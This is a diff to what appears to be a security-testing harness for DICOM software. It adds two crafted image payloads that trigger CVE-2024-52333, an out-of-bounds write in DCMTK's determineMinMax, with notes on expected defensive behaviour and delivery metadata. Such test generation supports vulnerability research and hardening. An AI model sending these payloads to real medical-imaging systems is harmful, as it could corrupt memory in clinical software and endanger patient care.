@@ -255,6 +255,95 @@ class _CVEAttacksPixel:
         return results
 
     # -------------------------------------------------------------------------
+    # CVE-2024-52333: DCMTK determineMinMax improper array index -> OOB write
+    # -------------------------------------------------------------------------
+
+    @staticmethod
+    def cve_2024_52333_determine_minmax_oob() -> List[AttackResult]:
+        """
+        CVE-2024-52333 (CVSS 3.1 7.8): improper array-index validation in
+        DCMTK ``dcmimgle`` ``determineMinMax`` (DCMTK 3.6.8) leading to an
+        out-of-bounds write.
+
+        Sibling of CVE-2024-47796 in the same ``determineMinMax`` /
+        ``nowindow`` path: a signed-pixel frame whose stored samples span a
+        range wider than the LUT the renderer allocates for
+        ``value - absmin`` drives the index outside the buffer. Distinct
+        trigger shape from the 47796 InputCount<Count zeroMem underflow:
+        here the stored values themselves (signed, with a RescaleSlope that
+        widens the range) push the LUT index past its allocation.
+        """
+        def _img(bits_alloc, bits_stored, high_bit, pixel_repr, rows, cols,
+                 pixel_bytes, rescale_intercept=None, rescale_slope=None):
+            ds = Dataset()
+            ds / Element(0x0008, 0x0060, 'CS', 'OT')             # Modality
+            ds / Element(0x0028, 0x0002, 'US', 1)                # Samples per Pixel
+            ds / Element(0x0028, 0x0004, 'CS', 'MONOCHROME2')    # Photometric
+            ds / Element(0x0028, 0x0010, 'US', rows)             # Rows
+            ds / Element(0x0028, 0x0011, 'US', cols)             # Columns
+            ds / Element(0x0028, 0x0100, 'US', bits_alloc)       # Bits Allocated
+            ds / Element(0x0028, 0x0101, 'US', bits_stored)      # Bits Stored
+            ds / Element(0x0028, 0x0102, 'US', high_bit)         # High Bit
+            ds / Element(0x0028, 0x0103, 'US', pixel_repr)       # Pixel Representation
+            if rescale_intercept is not None:
+                ds / Element(0x0028, 0x1052, 'DS', str(rescale_intercept))
+            if rescale_slope is not None:
+                ds / Element(0x0028, 0x1053, 'DS', str(rescale_slope))
+            ds / Element.raw(tag=0x7FE00010, vr=b'OW', value=pixel_bytes)
+            return DicomFile.build(
+                ds.encode(implicit_vr=False),
+                sop_class_uid=SECONDARY_CAPTURE_SOP_CLASS_UID,
+                sop_instance_uid=DEFAULT_SOP_INSTANCE_UID,
+            )
+
+        results = []
+
+        # Test 1: signed 16-bit frame spanning the full int16 range with a
+        # RescaleSlope of 2, so value - absmin exceeds the LUT sized for the
+        # stored range and indexes past the allocation.
+        results.append(AttackResult(
+            name='cve_2024_52333_01_signed_range_slope',
+            category='cve',
+            payload=_img(bits_alloc=16, bits_stored=16, high_bit=15,
+                         pixel_repr=1, rows=4, cols=4,
+                         pixel_bytes=struct.pack('<16h', *(
+                             [-32768, -16384, -1, 0, 1, 16384, 32767, 32767] * 2)),
+                         rescale_intercept=0, rescale_slope=2),
+            description='Signed 16-bit samples spanning [-32768, 32767] with '
+                        'RescaleSlope=2 so value-absmin overflows the LUT',
+            expected_behavior='Renderer must bound-check the LUT index against '
+                              'the allocated range before indexing',
+            metadata={'cve': 'CVE-2024-52333', 'product': 'DCMTK',
+                      'delivery_hint': 'cstore',
+                      'structural_trigger': True, 'bug_class': 'oob-write',
+                      'target_func': 'DiMonoInputPixelTemplate / determineMinMax',
+                      'cve_related': 'CVE-2024-47796'}
+        ))
+
+        # Test 2: unsigned 12-bit stored in 16-bit allocated, High Bit below
+        # Bits Stored, so the mask/shift used to extract each sample drives
+        # the index outside the min/max window computed from the raw bytes.
+        results.append(AttackResult(
+            name='cve_2024_52333_02_highbit_below_stored',
+            category='cve',
+            payload=_img(bits_alloc=16, bits_stored=12, high_bit=7,
+                         pixel_repr=0, rows=4, cols=4,
+                         pixel_bytes=b'\xff\xff' * 16,
+                         rescale_intercept=0, rescale_slope=1),
+            description='Bits Stored=12 with High Bit=7 (below Bits Stored) '
+                        'and all-0xFF samples',
+            expected_behavior='Renderer must validate High Bit against Bits '
+                              'Stored before computing the min/max index range',
+            metadata={'cve': 'CVE-2024-52333', 'product': 'DCMTK',
+                      'delivery_hint': 'cstore',
+                      'structural_trigger': True, 'bug_class': 'oob-write',
+                      'target_func': 'DiMonoInputPixelTemplate / determineMinMax',
+                      'cve_related': 'CVE-2024-47796'}
+        ))
+
+        return results
+
+    # -------------------------------------------------------------------------
     # CVE-2015-8979 (+ CVE-2019-1010228 / CVE-2021-41689): DCMTK dcmnet/DUL
     # string-handling overflow on the wire
     # -------------------------------------------------------------------------
